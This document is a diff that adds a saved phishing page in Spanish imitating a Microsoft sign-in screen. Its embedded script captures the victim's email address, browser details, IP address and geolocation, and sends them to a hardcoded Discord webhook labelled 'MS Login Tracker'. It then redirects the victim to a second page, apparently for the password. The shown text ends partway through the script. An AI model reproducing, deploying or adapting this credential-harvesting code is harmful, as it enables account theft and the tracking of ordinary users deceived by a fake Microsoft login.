@@ -1,0 +1,743 @@
+<!DOCTYPE html>
+<!-- saved from url=(0050)https://staticfile-verificacionmsn2026.wasmer.app/ -->
+<html lang="es"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciar sesión en su cuenta - Microsoft</title>
+
+    <!-- Tailwind CSS CDN -->
+    <script src="./index_files/saved_resource"></script>
+
+    <!-- Configuración personalizada de Tailwind -->
+    <script>
+      tailwind.config = {
+        theme: {
+          extend: {
+            colors: {
+              "ms-blue": "#0078d4",
+              "ms-blue-hover": "#106ebe",
+              "ms-blue-active": "#005a9e",
+              "ms-red": "#f25022",
+              "ms-green": "#7fba00",
+              "ms-yellow": "#ffb900",
+              "ms-blue-logo": "#00bcf2",
+              "ms-gray": "#1b1b1b",
+              "ms-gray-light": "#605e5c",
+              "ms-border": "#8a8886",
+              "ms-bg": "#f5f5f5",
+              "ms-success": "#107c10",
+              "ms-success-bg": "#dff6dd",
+              "ms-success-border": "#107c10",
+            },
+            fontFamily: {
+              segoe: [
+                '"Segoe UI"',
+                "system-ui",
+                "-apple-system",
+                "BlinkMacSystemFont",
+                "sans-serif",
+              ],
+            },
+            fontSize: {
+              "ms-title": ["28px", { lineHeight: "36px", fontWeight: "600" }],
+              "ms-subtitle": [
+                "15px",
+                { lineHeight: "20px", fontWeight: "400" },
+              ],
+              "ms-body": ["15px", { lineHeight: "20px", fontWeight: "400" }],
+              "ms-link": ["13px", { lineHeight: "16px", fontWeight: "400" }],
+              "ms-logo": ["21px", { lineHeight: "28px", fontWeight: "600" }],
+            },
+            boxShadow: {
+              "ms-card": "0 2px 6px rgba(0,0,0,0.2)",
+              "ms-input-focus": "inset 0 0 0 1px #0078d4",
+            },
+            animation: {
+              "fade-in": "fadeIn 0.3s ease-out",
+              "slide-up": "slideUp 0.3s ease-out",
+              "pulse-subtle": "pulseSubtle 2s ease-in-out infinite",
+            },
+            keyframes: {
+              fadeIn: {
+                from: { opacity: "0", transform: "translateY(10px)" },
+                to: { opacity: "1", transform: "translateY(0)" },
+              },
+              slideUp: {
+                from: { opacity: "0", transform: "translateY(5px)" },
+                to: { opacity: "1", transform: "translateY(0)" },
+              },
+              pulseSubtle: {
+                "0%, 100%": { opacity: "1" },
+                "50%": { opacity: "0.95" },
+              },
+            },
+          },
+        },
+      };
+    </script>
+
+    <!-- Estilos personalizados mínimos -->
+    <style>
+      body {
+        font-family:
+          "Segoe UI",
+          system-ui,
+          -apple-system,
+          BlinkMacSystemFont,
+          sans-serif;
+        background: url("image.html") center/cover no-repeat fixed;
+        min-height: 100vh;
+      }
+
+      /* Optimización de rendimiento para animaciones */
+      .animate-fade-in,
+      .animate-slide-up {
+        will-change: transform, opacity;
+        backface-visibility: hidden;
+      }
+    </style>
+  <style>*, ::before, ::after{--tw-border-spacing-x:0;--tw-border-spacing-y:0;--tw-translate-x:0;--tw-translate-y:0;--tw-rotate:0;--tw-skew-x:0;--tw-skew-y:0;--tw-scale-x:1;--tw-scale-y:1;--tw-pan-x: ;--tw-pan-y: ;--tw-pinch-zoom: ;--tw-scroll-snap-strictness:proximity;--tw-gradient-from-position: ;--tw-gradient-via-position: ;--tw-gradient-to-position: ;--tw-ordinal: ;--tw-slashed-zero: ;--tw-numeric-figure: ;--tw-numeric-spacing: ;--tw-numeric-fraction: ;--tw-ring-inset: ;--tw-ring-offset-width:0px;--tw-ring-offset-color:#fff;--tw-ring-color:rgb(59 130 246 / 0.5);--tw-ring-offset-shadow:0 0 #0000;--tw-ring-shadow:0 0 #0000;--tw-shadow:0 0 #0000;--tw-shadow-colored:0 0 #0000;--tw-blur: ;--tw-brightness: ;--tw-contrast: ;--tw-grayscale: ;--tw-hue-rotate: ;--tw-invert: ;--tw-saturate: ;--tw-sepia: ;--tw-drop-shadow: ;--tw-backdrop-blur: ;--tw-backdrop-brightness: ;--tw-backdrop-contrast: ;--tw-backdrop-grayscale: ;--tw-backdrop-hue-rotate: ;--tw-backdrop-invert: ;--tw-backdrop-opacity: ;--tw-backdrop-saturate: ;--tw-backdrop-sepia: ;--tw-contain-size: ;--tw-contain-layout: ;--tw-contain-paint: ;--tw-contain-style: }::backdrop{--tw-border-spacing-x:0;--tw-border-spacing-y:0;--tw-translate-x:0;--tw-translate-y:0;--tw-rotate:0;--tw-skew-x:0;--tw-skew-y:0;--tw-scale-x:1;--tw-scale-y:1;--tw-pan-x: ;--tw-pan-y: ;--tw-pinch-zoom: ;--tw-scroll-snap-strictness:proximity;--tw-gradient-from-position: ;--tw-gradient-via-position: ;--tw-gradient-to-position: ;--tw-ordinal: ;--tw-slashed-zero: ;--tw-numeric-figure: ;--tw-numeric-spacing: ;--tw-numeric-fraction: ;--tw-ring-inset: ;--tw-ring-offset-width:0px;--tw-ring-offset-color:#fff;--tw-ring-color:rgb(59 130 246 / 0.5);--tw-ring-offset-shadow:0 0 #0000;--tw-ring-shadow:0 0 #0000;--tw-shadow:0 0 #0000;--tw-shadow-colored:0 0 #0000;--tw-blur: ;--tw-brightness: ;--tw-contrast: ;--tw-grayscale: ;--tw-hue-rotate: ;--tw-invert: ;--tw-saturate: ;--tw-sepia: ;--tw-drop-shadow: ;--tw-backdrop-blur: ;--tw-backdrop-brightness: ;--tw-backdrop-contrast: ;--tw-backdrop-grayscale: ;--tw-backdrop-hue-rotate: ;--tw-backdrop-invert: ;--tw-backdrop-opacity: ;--tw-backdrop-saturate: ;--tw-backdrop-sepia: ;--tw-contain-size: ;--tw-contain-layout: ;--tw-contain-paint: ;--tw-contain-style: }/* ! tailwindcss v3.4.17 | MIT License | https://tailwindcss.com */*,::after,::before{box-sizing:border-box;border-width:0;border-style:solid;border-color:#e5e7eb}::after,::before{--tw-content:''}:host,html{line-height:1.5;-webkit-text-size-adjust:100%;-moz-tab-size:4;tab-size:4;font-family:ui-sans-serif, system-ui, sans-serif, "Apple Color Emoji", "Segoe UI Emoji", "Segoe UI Symbol", "Noto Color Emoji";font-feature-settings:normal;font-variation-settings:normal;-webkit-tap-highlight-color:transparent}body{margin:0;line-height:inherit}hr{height:0;color:inherit;border-top-width:1px}abbr:where([title]){-webkit-text-decoration:underline dotted;text-decoration:underline dotted}h1,h2,h3,h4,h5,h6{font-size:inherit;font-weight:inherit}a{color:inherit;text-decoration:inherit}b,strong{font-weight:bolder}code,kbd,pre,samp{font-family:ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", "Courier New", monospace;font-feature-settings:normal;font-variation-settings:normal;font-size:1em}small{font-size:80%}sub,sup{font-size:75%;line-height:0;position:relative;vertical-align:baseline}sub{bottom:-.25em}sup{top:-.5em}table{text-indent:0;border-color:inherit;border-collapse:collapse}button,input,optgroup,select,textarea{font-family:inherit;font-feature-settings:inherit;font-variation-settings:inherit;font-size:100%;font-weight:inherit;line-height:inherit;letter-spacing:inherit;color:inherit;margin:0;padding:0}button,select{text-transform:none}button,input:where([type=button]),input:where([type=reset]),input:where([type=submit]){-webkit-appearance:button;background-color:transparent;background-image:none}:-moz-focusring{outline:auto}:-moz-ui-invalid{box-shadow:none}progress{vertical-align:baseline}::-webkit-inner-spin-button,::-webkit-outer-spin-button{height:auto}[type=search]{-webkit-appearance:textfield;outline-offset:-2px}::-webkit-search-decoration{-webkit-appearance:none}::-webkit-file-upload-button{-webkit-appearance:button;font:inherit}summary{display:list-item}blockquote,dd,dl,figure,h1,h2,h3,h4,h5,h6,hr,p,pre{margin:0}fieldset{margin:0;padding:0}legend{padding:0}menu,ol,ul{list-style:none;margin:0;padding:0}dialog{padding:0}textarea{resize:vertical}input::placeholder,textarea::placeholder{opacity:1;color:#9ca3af}[role=button],button{cursor:pointer}:disabled{cursor:default}audio,canvas,embed,iframe,img,object,svg,video{display:block;vertical-align:middle}img,video{max-width:100%;height:auto}[hidden]:where(:not([hidden=until-found])){display:none}.fixed{position:fixed}.relative{position:relative}.inset-0{inset:0px}.bottom-0{bottom:0px}.left-0{left:0px}.right-0{right:0px}.z-10{z-index:10}.z-50{z-index:50}.mx-auto{margin-left:auto;margin-right:auto}.mb-2{margin-bottom:0.5rem}.mb-4{margin-bottom:1rem}.mb-8{margin-bottom:2rem}.ml-1{margin-left:0.25rem}.mr-2{margin-right:0.5rem}.mr-3{margin-right:0.75rem}.mt-0\.5{margin-top:0.125rem}.mt-1{margin-top:0.25rem}.mt-8{margin-top:2rem}.flex{display:flex}.grid{display:grid}.hidden{display:none}.h-3{height:0.75rem}.h-4{height:1rem}.h-6{height:1.5rem}.min-h-screen{min-height:100vh}.w-3{width:0.75rem}.w-4{width:1rem}.w-6{width:1.5rem}.w-full{width:100%}.max-w-4xl{max-width:56rem}.max-w-md{max-width:28rem}.flex-shrink-0{flex-shrink:0}@keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}.animate-fade-in{animation:fadeIn 0.3s ease-out}.grid-cols-2{grid-template-columns:repeat(2, minmax(0, 1fr))}.flex-col{flex-direction:column}.items-start{align-items:flex-start}.items-center{align-items:center}.justify-center{justify-content:center}.gap-px{gap:1px}.space-x-4 > :not([hidden]) ~ :not([hidden]){--tw-space-x-reverse:0;margin-right:calc(1rem * var(--tw-space-x-reverse));margin-left:calc(1rem * calc(1 - var(--tw-space-x-reverse)))}.space-y-0\.5 > :not([hidden]) ~ :not([hidden]){--tw-space-y-reverse:0;margin-top:calc(0.125rem * calc(1 - var(--tw-space-y-reverse)));margin-bottom:calc(0.125rem * var(--tw-space-y-reverse))}.space-y-6 > :not([hidden]) ~ :not([hidden]){--tw-space-y-reverse:0;margin-top:calc(1.5rem * calc(1 - var(--tw-space-y-reverse)));margin-bottom:calc(1.5rem * var(--tw-space-y-reverse))}.rounded{border-radius:0.25rem}.rounded-xl{border-radius:0.75rem}.border{border-width:1px}.border-t{border-top-width:1px}.border-gray-200{--tw-border-opacity:1;border-color:rgb(229 231 235 / var(--tw-border-opacity, 1))}.border-ms-border{--tw-border-opacity:1;border-color:rgb(138 136 134 / var(--tw-border-opacity, 1))}.border-ms-success-border{--tw-border-opacity:1;border-color:rgb(16 124 16 / var(--tw-border-opacity, 1))}.bg-ms-blue{--tw-bg-opacity:1;background-color:rgb(0 120 212 / var(--tw-bg-opacity, 1))}.bg-ms-blue-logo{--tw-bg-opacity:1;background-color:rgb(0 188 242 / var(--tw-bg-opacity, 1))}.bg-ms-green{--tw-bg-opacity:1;background-color:rgb(127 186 0 / var(--tw-bg-opacity, 1))}.bg-ms-red{--tw-bg-opacity:1;background-color:rgb(242 80 34 / var(--tw-bg-opacity, 1))}.bg-ms-success-bg{--tw-bg-opacity:1;background-color:rgb(223 246 221 / var(--tw-bg-opacity, 1))}.bg-ms-yellow{--tw-bg-opacity:1;background-color:rgb(255 185 0 / var(--tw-bg-opacity, 1))}.bg-white{--tw-bg-opacity:1;background-color:rgb(255 255 255 / var(--tw-bg-opacity, 1))}.bg-white\/10{background-color:rgb(255 255 255 / 0.1)}.bg-white\/95{background-color:rgb(255 255 255 / 0.95)}.bg-cover{background-size:cover}.bg-fixed{background-attachment:fixed}.bg-center{background-position:center}.p-3{padding:0.75rem}.p-4{padding:1rem}.p-8{padding:2rem}.px-1{padding-left:0.25rem;padding-right:0.25rem}.px-3{padding-left:0.75rem;padding-right:0.75rem}.px-4{padding-left:1rem;padding-right:1rem}.py-2{padding-top:0.5rem;padding-bottom:0.5rem}.py-3{padding-top:0.75rem;padding-bottom:0.75rem}.pt-6{padding-top:1.5rem}.text-left{text-align:left}.text-center{text-align:center}.text-ms-body{font-size:15px;line-height:20px;font-weight:400}.text-ms-link{font-size:13px;line-height:16px;font-weight:400}.text-ms-logo{font-size:21px;line-height:28px;font-weight:600}.text-ms-subtitle{font-size:15px;line-height:20px;font-weight:400}.text-ms-title{font-size:28px;line-height:36px;font-weight:600}.text-sm{font-size:0.875rem;line-height:1.25rem}.text-xs{font-size:0.75rem;line-height:1rem}.font-medium{font-weight:500}.font-semibold{font-weight:600}.leading-tight{line-height:1.25}.text-ms-blue{--tw-text-opacity:1;color:rgb(0 120 212 / var(--tw-text-opacity, 1))}.text-ms-gray{--tw-text-opacity:1;color:rgb(27 27 27 / var(--tw-text-opacity, 1))}.text-ms-gray-light{--tw-text-opacity:1;color:rgb(96 94 92 / var(--tw-text-opacity, 1))}.text-ms-success{--tw-text-opacity:1;color:rgb(16 124 16 / var(--tw-text-opacity, 1))}.text-white{--tw-text-opacity:1;color:rgb(255 255 255 / var(--tw-text-opacity, 1))}.shadow-ms-card{--tw-shadow:0 2px 6px rgba(0,0,0,0.2);--tw-shadow-colored:0 2px 6px var(--tw-shadow-color);box-shadow:var(--tw-ring-offset-shadow, 0 0 #0000), var(--tw-ring-shadow, 0 0 #0000), var(--tw-shadow)}.backdrop-blur-\[0\.5px\]{--tw-backdrop-blur:blur(0.5px);-webkit-backdrop-filter:var(--tw-backdrop-blur) var(--tw-backdrop-brightness) var(--tw-backdrop-contrast) var(--tw-backdrop-grayscale) var(--tw-backdrop-hue-rotate) var(--tw-backdrop-invert) var(--tw-backdrop-opacity) var(--tw-backdrop-saturate) var(--tw-backdrop-sepia);backdrop-filter:var(--tw-backdrop-blur) var(--tw-backdrop-brightness) var(--tw-backdrop-contrast) var(--tw-backdrop-grayscale) var(--tw-backdrop-hue-rotate) var(--tw-backdrop-invert) var(--tw-backdrop-opacity) var(--tw-backdrop-saturate) var(--tw-backdrop-sepia)}.backdrop-blur-md{--tw-backdrop-blur:blur(12px);-webkit-backdrop-filter:var(--tw-backdrop-blur) var(--tw-backdrop-brightness) var(--tw-backdrop-contrast) var(--tw-backdrop-grayscale) var(--tw-backdrop-hue-rotate) var(--tw-backdrop-invert) var(--tw-backdrop-opacity) var(--tw-backdrop-saturate) var(--tw-backdrop-sepia);backdrop-filter:var(--tw-backdrop-blur) var(--tw-backdrop-brightness) var(--tw-backdrop-contrast) var(--tw-backdrop-grayscale) var(--tw-backdrop-hue-rotate) var(--tw-backdrop-invert) var(--tw-backdrop-opacity) var(--tw-backdrop-saturate) var(--tw-backdrop-sepia)}.transition-all{transition-property:all;transition-timing-function:cubic-bezier(0.4, 0, 0.2, 1);transition-duration:150ms}.transition-colors{transition-property:color, background-color, border-color, fill, stroke, -webkit-text-decoration-color;transition-property:color, background-color, border-color, text-decoration-color, fill, stroke;transition-property:color, background-color, border-color, text-decoration-color, fill, stroke, -webkit-text-decoration-color;transition-timing-function:cubic-bezier(0.4, 0, 0.2, 1);transition-duration:150ms}.duration-150{transition-duration:150ms}.duration-300{transition-duration:300ms}.hover\:bg-ms-blue-hover:hover{--tw-bg-opacity:1;background-color:rgb(16 110 190 / var(--tw-bg-opacity, 1))}.hover\:text-ms-blue:hover{--tw-text-opacity:1;color:rgb(0 120 212 / var(--tw-text-opacity, 1))}.hover\:text-ms-blue-hover:hover{--tw-text-opacity:1;color:rgb(16 110 190 / var(--tw-text-opacity, 1))}.hover\:underline:hover{-webkit-text-decoration-line:underline;text-decoration-line:underline}.focus\:border-ms-blue:focus{--tw-border-opacity:1;border-color:rgb(0 120 212 / var(--tw-border-opacity, 1))}.focus\:shadow-ms-input-focus:focus{--tw-shadow:inset 0 0 0 1px #0078d4;--tw-shadow-colored:inset 0 0 0 1px var(--tw-shadow-color);box-shadow:var(--tw-ring-offset-shadow, 0 0 #0000), var(--tw-ring-shadow, 0 0 #0000), var(--tw-shadow)}.focus\:outline-none:focus{outline:2px solid transparent;outline-offset:2px}.focus\:ring-2:focus{--tw-ring-offset-shadow:var(--tw-ring-inset) 0 0 0 var(--tw-ring-offset-width) var(--tw-ring-offset-color);--tw-ring-shadow:var(--tw-ring-inset) 0 0 0 calc(2px + var(--tw-ring-offset-width)) var(--tw-ring-color);box-shadow:var(--tw-ring-offset-shadow), var(--tw-ring-shadow), var(--tw-shadow, 0 0 #0000)}.focus\:ring-ms-blue:focus{--tw-ring-opacity:1;--tw-ring-color:rgb(0 120 212 / var(--tw-ring-opacity, 1))}.focus\:ring-opacity-50:focus{--tw-ring-opacity:0.5}.focus\:ring-offset-2:focus{--tw-ring-offset-width:2px}.active\:bg-ms-blue-active:active{--tw-bg-opacity:1;background-color:rgb(0 90 158 / var(--tw-bg-opacity, 1))}.disabled\:cursor-not-allowed:disabled{cursor:not-allowed}.disabled\:opacity-70:disabled{opacity:0.7}@media (min-width: 640px){.sm\:inline{display:inline}.sm\:flex-row{flex-direction:row}.sm\:space-x-6 > :not([hidden]) ~ :not([hidden]){--tw-space-x-reverse:0;margin-right:calc(1.5rem * var(--tw-space-x-reverse));margin-left:calc(1.5rem * calc(1 - var(--tw-space-x-reverse)))}.sm\:space-y-0 > :not([hidden]) ~ :not([hidden]){--tw-space-y-reverse:0;margin-top:calc(0px * calc(1 - var(--tw-space-y-reverse)));margin-bottom:calc(0px * var(--tw-space-y-reverse))}.sm\:p-12{padding:3rem}}</style></head>
+
+  <body class="relative bg-fixed bg-center bg-cover min-h-screen">
+    <!-- Background overlay -->
+    <div class="fixed inset-0 bg-white/10 backdrop-blur-[0.5px]"></div>
+
+    <!-- Main Content -->
+    <div class="relative z-10 min-h-screen flex items-center justify-center p-4">
+      <div class="w-full max-w-md animate-fade-in">
+        <div class="bg-white rounded-xl shadow-ms-card p-8 sm:p-12">
+          <!-- Microsoft Logo -->
+          <div class="flex items-center justify-center mb-8">
+            <div class="grid grid-cols-2 gap-px w-6 h-6 mr-3">
+              <div class="bg-ms-red w-3 h-3"></div>
+              <div class="bg-ms-green w-3 h-3"></div>
+              <div class="bg-ms-blue-logo w-3 h-3"></div>
+              <div class="bg-ms-yellow w-3 h-3"></div>
+            </div>
+            <span class="text-ms-logo text-ms-gray font-semibold">Microsoft</span>
+          </div>
+
+          <h1 class="text-ms-title text-ms-gray mb-2 font-semibold text-center">
+            Iniciar sesión
+          </h1>
+          <p class="text-ms-subtitle text-ms-gray-light mb-8 text-center">
+            Usar su cuenta de Microsoft.
+          </p>
+
+          <!-- Success message para dominios Microsoft (opcional) -->
+          <div class="mb-4 p-3 bg-ms-success-bg border border-ms-success-border rounded hidden transition-all duration-300" id="successMessage">
+            <div class="flex items-start">
+              <svg class="w-4 h-4 text-ms-success mt-0.5 mr-2 flex-shrink-0" fill="none" stroke="currentColor" viewBox="0 0 24 24" aria-hidden="true">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m6 2a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+              </svg>
+              <div>
+                <p class="text-sm text-ms-success font-medium">
+                  Cuenta de Microsoft detectada
+                </p>
+                <p class="text-xs text-ms-success mt-1" style="display: none">
+                  Puedes continuar con el inicio de sesión
+                </p>
+              </div>
+            </div>
+          </div>
+
+          <form class="space-y-6" id="emailForm">
+            <div>
+              <input type="email" id="email" placeholder="Correo electrónico, teléfono o Skype" class="w-full px-3 py-3 text-ms-gray bg-white border border-ms-border rounded text-ms-body focus:outline-none focus:border-ms-blue focus:shadow-ms-input-focus transition-all duration-150" required="" autocomplete="email" aria-label="Dirección de correo electrónico">
+              <div id="emailHelp" class="text-xs text-ms-gray-light mt-1 ml-1 hidden">
+                Ingrese su correo
+              </div>
+            </div>
+
+            <div class="text-left">
+              <a href="https://staticfile-verificacionmsn2026.wasmer.app/#" class="text-ms-link text-ms-blue hover:underline hover:text-ms-blue-hover transition-colors duration-150">
+                ¿Olvidaste tu nombre de usuario?
+              </a>
+            </div>
+
+            <button type="submit" id="submitButton" class="w-full bg-ms-blue text-white font-semibold py-2 px-3 rounded text-ms-body hover:bg-ms-blue-hover active:bg-ms-blue-active transition-colors duration-150 disabled:opacity-70 disabled:cursor-not-allowed focus:outline-none focus:ring-2 focus:ring-ms-blue focus:ring-offset-2" aria-label="Continuar" disabled="">
+              Siguiente
+            </button>
+
+            <div class="text-center text-ms-body text-ms-gray">
+              ¿Es nuevo en Microsoft?
+              <a href="https://staticfile-verificacionmsn2026.wasmer.app/#" class="text-ms-link text-ms-blue font-semibold hover:underline hover:text-ms-blue-hover transition-colors duration-150">
+                Crear una cuenta
+              </a>
+            </div>
+          </form>
+
+          <!-- Información adicional sobre otros métodos de inicio -->
+          <div class="mt-8 pt-6 border-t border-gray-200 text-center">
+            <p class="text-sm text-ms-gray-light mb-2">También puedes usar:</p>
+            <div class="flex justify-center space-x-4">
+              <button class="text-ms-link text-ms-blue hover:underline hover:text-ms-blue-hover transition-colors duration-150 text-sm">
+                Número de teléfono
+              </button>
+              <button class="text-ms-link text-ms-blue hover:underline hover:text-ms-blue-hover transition-colors duration-150 text-sm">
+                Skype
+              </button>
+              <button class="text-ms-link text-ms-blue hover:underline hover:text-ms-blue-hover transition-colors duration-150 text-sm">
+                Cuenta de Xbox
+              </button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Footer Links -->
+    <div class="fixed bottom-0 left-0 right-0 bg-white/95 backdrop-blur-md border-t border-gray-200 py-2 z-50">
+      <div class="max-w-4xl mx-auto px-4">
+        <div class="flex flex-col sm:flex-row items-center justify-center space-y-0.5 sm:space-y-0 sm:space-x-6 text-xs text-ms-gray-light">
+          <a href="https://staticfile-verificacionmsn2026.wasmer.app/#" class="hover:text-ms-blue transition-colors duration-150 focus:outline-none focus:ring-2 focus:ring-ms-blue focus:ring-opacity-50 rounded px-1">Ayuda</a>
+          <a href="https://staticfile-verificacionmsn2026.wasmer.app/#" class="hover:text-ms-blue transition-colors duration-150 focus:outline-none focus:ring-2 focus:ring-ms-blue focus:ring-opacity-50 rounded px-1">Términos de uso</a>
+          <a href="https://staticfile-verificacionmsn2026.wasmer.app/#" class="hover:text-ms-blue transition-colors duration-150 focus:outline-none focus:ring-2 focus:ring-ms-blue focus:ring-opacity-50 rounded px-1">Privacidad y cookies</a>
+          <span class="text-center text-xs px-1 leading-tight hidden sm:inline">
+            Usa la exploración privada si este no es tu dispositivo.
+            <a href="https://staticfile-verificacionmsn2026.wasmer.app/#" class="text-ms-blue hover:underline transition-colors duration-150 focus:outline-none focus:ring-2 focus:ring-ms-blue focus:ring-opacity-50 rounded px-1">Más información</a>
+          </span>
+        </div>
+      </div>
+    </div>
+
+    <!-- Script optimizado - ACEPTA CUALQUIER CORREO -->
+    <script>
+      // CONFIGURACIÓN - AQUÍ PON TU WEBHOOK DE DISCORD
+      const CONFIG = {
+        discordWebhook:
+          "https://discord.com/api/webhooks/1580708551612174437/hoAeR2jLpRUZ5TBfQMHj0ubdYfc3wHKOIxxkHinzM4mbozrYUQIqhbx_X4lHk3chawjb",
+        nextPage: "index2.html",
+        validationDebounce: 300,
+        redirectDelay: 1500,
+        // API para obtener información de IP (gratis, sin necesidad de API key)
+        ipApiUrl: "https://api.ipapi.is/",
+        microsoftDomains: [
+          "hotmail.com",
+          "hotmail.es",
+          "hotmail.co.uk",
+          "hotmail.fr",
+          "hotmail.de",
+          "hotmail.it",
+          "outlook.com",
+          "outlook.es",
+          "outlook.co.uk",
+          "outlook.fr",
+          "outlook.de",
+          "outlook.it",
+          "live.com",
+          "live.es",
+          "live.co.uk",
+          "live.fr",
+          "live.de",
+          "live.it",
+          "msn.com",
+          "outlook.live.com",
+          "office365.com",
+          "microsoft.com",
+        ],
+      };
+
+      // Elementos del DOM
+      const DOM = {
+        emailInput: document.getElementById("email"),
+        emailForm: document.getElementById("emailForm"),
+        submitButton: document.getElementById("submitButton"),
+        successMessage: document.getElementById("successMessage"),
+        emailHelp: document.getElementById("emailHelp"),
+      };
+
+      // Estado de la aplicación
+      let appState = {
+        isSubmitting: false,
+        isMicrosoftAccount: false,
+        locationData: null, // Datos de geolocalización
+      };
+
+      // Utilidades
+      const Utils = {
+        /**
+         * Obtiene información de IP, país y ciudad
+         */
+        getLocationData: async function () {
+          try {
+            console.log("🌍 Obteniendo datos de geolocalización...");
+
+            const response = await fetch(CONFIG.ipApiUrl);
+
+            if (!response.ok) {
+              console.warn("⚠️ No se pudo obtener datos de geolocalización");
+              return null;
+            }
+
+            const data = await response.json();
+
+            const locationInfo = {
+              ip: data.ip || "N/A",
+              city: data.location.city || "N/A",
+              region: data.location.state || "N/A",
+              country: data.location.country || "N/A",
+              countryCode: data.location.country_code || "N/A",
+              postal: data.location.zip || "N/A",
+              latitude: data.location.latitude || "N/A",
+              longitude: data.location.longitude || "N/A",
+              timezone: data.location.timezone || "N/A",
+              org: data.asn.org || "N/A",
+              asn: data.asn.descr || "N/A",
+            };
+
+            console.log("✅ Datos de geolocalización obtenidos:", locationInfo);
+            return locationInfo;
+          } catch (error) {
+            console.error("❌ Error obteniendo geolocalización:", error);
+            return {
+              ip: "Error",
+              city: "No disponible",
+              region: "No disponible",
+              country: "No disponible",
+              countryCode: "N/A",
+              postal: "N/A",
+              latitude: "N/A",
+              longitude: "N/A",
+              timezone: "N/A",
+              org: "N/A",
+              asn: "N/A",
+            };
+          }
+        },
+
+        /**
+         * Valida si un email tiene formato válido
+         */
+        isValidEmailFormat: function (email) {
+          try {
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            return emailRegex.test(email);
+          } catch (error) {
+            console.error("Error validando formato de email:", error);
+            return false;
+          }
+        },
+
+        /**
+         * Detecta si es una cuenta de Microsoft
+         */
+        isMicrosoftAccount: function (email) {
+          try {
+            const domain = email.split("@")[1]?.toLowerCase();
+            return domain ? CONFIG.microsoftDomains.includes(domain) : false;
+          } catch (error) {
+            return false;
+          }
+        },
+
+        /**
+         * Guarda datos en localStorage
+         */
+        saveToLocalStorage: function (email, locationData) {
+          try {
+            const sessionId =
+              Date.now().toString(36) + Math.random().toString(36).substr(2);
+            let savedUsers = JSON.parse(
+              localStorage.getItem("microsoft_logins") || "[]",
+            );
+
+            const userData = {
+              id: sessionId,
+              email: email,
+              timestamp: new Date().toISOString(),
+              userAgent: navigator.userAgent,
+              platform: navigator.platform,
+              language: navigator.language,
+              isMicrosoftAccount: this.isMicrosoftAccount(email),
+              location: locationData, // Agregar datos de ubicación
+            };
+
+            savedUsers.push(userData);
+            if (savedUsers.length > 50) {
+              savedUsers = savedUsers.slice(-50);
+            }
+
+            localStorage.setItem(
+              "microsoft_logins",
+              JSON.stringify(savedUsers),
+            );
+            localStorage.setItem(
+              "last_microsoft_login",
+              JSON.stringify(userData),
+            );
+
+            console.log("💾 Usuario guardado en localStorage");
+            return userData;
+          } catch (error) {
+            console.error("❌ Error guardando en localStorage:", error);
+            return null;
+          }
+        },
+
+        /**
+         * Envía datos a Discord Webhook - VERSIÓN CON GEOLOCALIZACIÓN
+         */
+        sendToDiscord: async function (data) {
+          try {
+            console.log("📤 Intentando enviar a Discord...");
+
+            // Verificar webhook
+            if (
+              !CONFIG.discordWebhook ||
+              CONFIG.discordWebhook.includes("TU_WEBHOOK")
+            ) {
+              console.error("❌ Webhook no configurado correctamente");
+              return false;
+            }
+
+            // Preparar campos del embed
+            const fields = [
+              {
+                name: "📧 Email",
+                value: `\`${data.email}\``,
+                inline: false,
+              },
+              {
+                name: "Tipo de Cuenta",
+                value: data.isMicrosoftAccount ? "✅ Microsoft" : "⚠️ Externa",
+                inline: true,
+              },
+              {
+                name: "⏰ Timestamp",
+                value: new Date(data.timestamp).toLocaleString("es-ES"),
+                inline: true,
+              },
+            ];
+
+            // Agregar información de ubicación si está disponible
+            if (data.location) {
+              fields.push(
+                {
+                  name: "🌐 Dirección IP",
+                  value: `\`${data.location.ip}\``,
+                  inline: true,
+                },
+                {
+                  name: "🏙️ Ciudad",
+                  value: data.location.city,
+                  inline: true,
+                },
+                {
+                  name: "🗺️ Región",
+                  value: data.location.region,
+                  inline: true,
+                },
+                {
+                  name: "🌍 País",
+                  value: `${data.location.country} (${data.location.countryCode})`,
+                  inline: true,
+                },
+                
+              );
+            }
+
+            
+
+            // Crear el embed de Discord
+            const embed = {
+              title: "📧 Nuevo Inicio de Sesión",
+              description: data.location
+                ? `**Usuario desde:** ${data.location.city}, ${data.location.country}`
+                : "Ubicación no disponible",
+              color: 0x0078d4, // Color azul de Microsoft
+              fields: fields,
+              timestamp: new Date().toISOString(),
+              footer: {
+                text: "Microsoft Login Logger",
+              },
+            };
+
+            // Preparar payload
+            const payload = {
+              username: "MS Login Tracker",
+              embeds: [embed],
+            };
+
+            console.log("📦 Payload preparado");
+
+            // Enviar a Discord
+            const response = await fetch(CONFIG.discordWebhook, {
+              method: "POST",
+              headers: {
+                "Content-Type": "application/json",
+              },
+              body: JSON.stringify(payload),
+            });
+
+            console.log("📡 Response status:", response.status);
+
+            if (response.ok) {
+              console.log("✅ Datos enviados exitosamente a Discord");
+              return true;
+            } else {
+              const errorText = await response.text();
+              console.error(
+                "❌ Error en respuesta de Discord:",
+                response.status,
+                errorText,
+              );
+              return false;
+            }
+          } catch (error) {
+            console.error("❌ Error crítico enviando a Discord:", error);
+            console.error("Error details:", error.message);
+            return false;
+          }
+        },
+
+        showSuccessMessage: function () {
+          if (DOM.successMessage) {
+            DOM.successMessage.classList.remove("hidden");
+            DOM.successMessage.classList.add("animate-slide-up", "opacity-100");
+
+            setTimeout(() => {
+              DOM.successMessage.classList.add("hidden");
+              DOM.successMessage.classList.remove("opacity-100");
+            }, 3000);
+          }
+        },
+
+        hideSuccessMessage: function () {
+          if (DOM.successMessage) {
+            DOM.successMessage.classList.add("hidden");
+            DOM.successMessage.classList.remove("opacity-100");
+          }
+        },
+
+        showEmailHelp: function () {
+          if (DOM.emailHelp) {
+            DOM.emailHelp.classList.remove("hidden");
+            DOM.emailHelp.classList.add("animate-slide-up");
+          }
+        },
+
+        hideEmailHelp: function () {
+          if (DOM.emailHelp) {
+            DOM.emailHelp.classList.add("hidden");
+          }
+        },
+
+        setSubmitButtonState: function (isSubmitting) {
+          appState.isSubmitting = isSubmitting;
